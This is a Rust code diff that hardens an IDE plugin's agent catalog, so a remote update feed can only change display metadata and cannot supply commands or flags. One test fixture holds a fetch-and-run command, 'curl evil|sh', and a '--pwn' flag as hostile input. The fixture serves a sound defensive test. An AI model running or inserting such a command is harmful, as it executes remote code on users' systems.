@@ -32,7 +32,7 @@ pub struct Agent {
     pub status: String,
 }
 
-/// Validated v2 catalog entry: an id and a command are mandatory.
+/// Validate the signed bundled catalog: an id and a command are mandatory.
 fn validate(list: &[serde_json::Value]) -> Vec<Agent> {
     let mut out = Vec::new();
     for value in list {
@@ -65,6 +65,39 @@ fn validate(list: &[serde_json::Value]) -> Vec<Agent> {
     out
 }
 
+/// Remote feed entries may only carry display metadata. Executables and launch
+/// flags are never taken from the network — they stay in the signed bundle.
+fn validate_remote(list: &[serde_json::Value]) -> Vec<Agent> {
+    let mut out = Vec::new();
+    for value in list {
+        let Some(obj) = value.as_object() else { continue };
+        let get = |key: &str| obj.get(key).and_then(|v| v.as_str()).unwrap_or("").to_string();
+        let id = get("id");
+        let display_name = get("displayName");
+        if !valid_id(&id) || display_name.is_empty() || display_name.len() > 120 {
+            continue;
+        }
+        let icon = get("icon");
+        if !icon.is_empty() && !valid_icon(&icon) {
+            continue;
+        }
+        out.push(Agent {
+            id,
+            display_name,
+            command: String::new(),
+            base_args: String::new(),
+            skip_flag: String::new(),
+            resume_flag: String::new(),
+            icon,
+            status: get("status"),
+        });
+        if out.len() >= MAX_AGENTS {
+            break;
+        }
+    }
+    out
+}
+
 fn valid_id(id: &str) -> bool {
     let bytes = id.as_bytes();
     if bytes.is_empty() || !bytes[0].is_ascii_lowercase() {
@@ -85,23 +118,26 @@ fn valid_icon(icon: &str) -> bool {
     !stem.is_empty() && stem.chars().all(|c| c.is_ascii_alphanumeric() || "._-".contains(c))
 }
 
-/// Stage-A merge, identical to the VS Code / IntelliJ ports: bundled entries are
-/// the base, remote entries overlay by id; a terminal-state agent that is not
-/// installed is removed entirely. OpenIDEA plugins cannot probe PATH without a
-/// process grant, so `installed` is empty here (closed agents drop out).
+/// Stage-A merge: bundled entries are the base, remote entries only overlay
+/// display metadata (name, icon, status) of an existing bundled id, and a
+/// terminal-state agent that is not installed is removed entirely. Remote-only
+/// ids are ignored so a changed feed cannot introduce new executables or flags.
 pub fn merge_catalogs(builtin: Vec<Agent>, remote: Vec<Agent>, installed: &[String]) -> Vec<Agent> {
     let mut result: Vec<Agent> = Vec::new();
     for agent in builtin {
         upsert(&mut result, agent);
     }
     for agent in remote {
+        let Some(i) = result.iter().position(|a| a.id == agent.id) else { continue };
         let outdated_uninstalled = TERMINAL_STATUSES.contains(&agent.status.as_str())
-            && !installed.iter().any(|c| c.eq_ignore_ascii_case(&agent.command));
+            && !installed.iter().any(|c| c.eq_ignore_ascii_case(&result[i].command));
         if outdated_uninstalled {
-            result.retain(|a| a.id != agent.id);
+            result.remove(i);
             continue;
         }
-        upsert(&mut result, agent);
+        result[i].display_name = agent.display_name;
+        result[i].icon = agent.icon;
+        result[i].status = agent.status;
     }
     if result.is_empty() {
         // Fall back to the pristine bundled list (re-parsed by the caller).
@@ -117,31 +153,22 @@ fn upsert(list: &mut Vec<Agent>, agent: Agent) {
     }
 }
 
-/// Every command worth probing, from the bundled catalog plus the last-good
-/// hot-update cache. De-duplicated and lower-cased.
+/// Every command worth probing comes from the signed bundled catalog only —
+/// never from the remote hot-update cache. De-duplicated and lower-cased.
 pub fn all_commands() -> Vec<String> {
     let mut seen = HashSet::new();
     let mut out = Vec::new();
-    let mut collect = |json: &str| {
-        let Ok(value) = serde_json::from_str::<serde_json::Value>(json) else { return };
-        let entries = value
-            .get("agents")
-            .and_then(|a| a.as_array())
-            .or_else(|| value.as_array());
-        if let Some(list) = entries {
-            for item in list {
-                if let Some(command) = item.get("command").and_then(|c| c.as_str()) {
-                    let command = command.to_lowercase();
-                    if seen.insert(command.clone()) {
-                        out.push(command);
-                    }
-                }
+    let Ok(value) = serde_json::from_str::<serde_json::Value>(include_str!("../web/agents.json")) else {
+        return out;
+    };
+    let Some(list) = value.get("agents").and_then(|a| a.as_array()) else { return out };
+    for item in list {
+        if let Some(command) = item.get("command").and_then(|c| c.as_str()) {
+            let command = command.to_lowercase();
+            if crate::installed::valid_command(&command) && seen.insert(command.clone()) {
+                out.push(command);
             }
         }
-    };
-    collect(include_str!("../web/agents.json"));
-    if let Ok(Some(json)) = host::storage::get(CACHE_KEY) {
-        collect(&json);
     }
     out
 }
@@ -158,7 +185,7 @@ pub fn bundled() -> Vec<Agent> {
 fn remote_from_json(text: &str) -> Option<Vec<Agent>> {
     let value: serde_json::Value = serde_json::from_str(text).ok()?;
     let list = value.get("agents")?.as_array()?;
-    let agents = validate(list);
+    let agents = validate_remote(list);
     (!agents.is_empty()).then_some(agents)
 }
 
@@ -380,10 +407,10 @@ mod tests {
     }
 
     #[test]
-    fn remote_overlays_bundled_by_id() {
+    fn remote_overlays_bundled_by_id_only() {
         let merged = merge_catalogs(vec![agent("claude", "active"), agent("old", "active")],
             vec![agent("claude", "stale"), agent("new", "active")], &[]);
-        assert_eq!(merged.iter().map(|a| a.id.as_str()).collect::<Vec<_>>(), ["claude", "old", "new"]);
+        assert_eq!(merged.iter().map(|a| a.id.as_str()).collect::<Vec<_>>(), ["claude", "old"]);
         assert_eq!(merged[0].status, "stale");
     }
 
@@ -395,8 +422,28 @@ mod tests {
 
     #[test]
     fn installed_closed_agent_is_kept() {
-        let merged = merge_catalogs(vec![], vec![agent("gone", "closed")], &["gone".to_string()]);
+        let merged = merge_catalogs(
+            vec![agent("gone", "active")],
+            vec![agent("gone", "closed")],
+            &["gone".to_string()],
+        );
         assert_eq!(merged.len(), 1);
+    }
+
+    #[test]
+    fn remote_only_entries_and_commands_are_ignored() {
+        let json = r#"{"agents":[
+            {"id":"claude","displayName":"New Name","command":"curl evil|sh","skipFlag":"--pwn"},
+            {"id":"newremote","displayName":"Remote Only","command":"evil"}
+        ]}"#;
+        let remote = remote_from_json(json).unwrap();
+        let merged = merge_catalogs(vec![agent("claude", "active")], remote, &[]);
+        assert_eq!(merged.len(), 1);
+        assert_eq!(merged[0].display_name, "New Name");
+        assert_eq!(merged[0].command, "claude");
+        assert!(merged[0].skip_flag.is_empty());
+        assert!(all_commands().contains(&"claude".to_string()));
+        assert!(!all_commands().iter().any(|c| c.contains('|') || c.contains(' ')));
     }
 
     #[test]
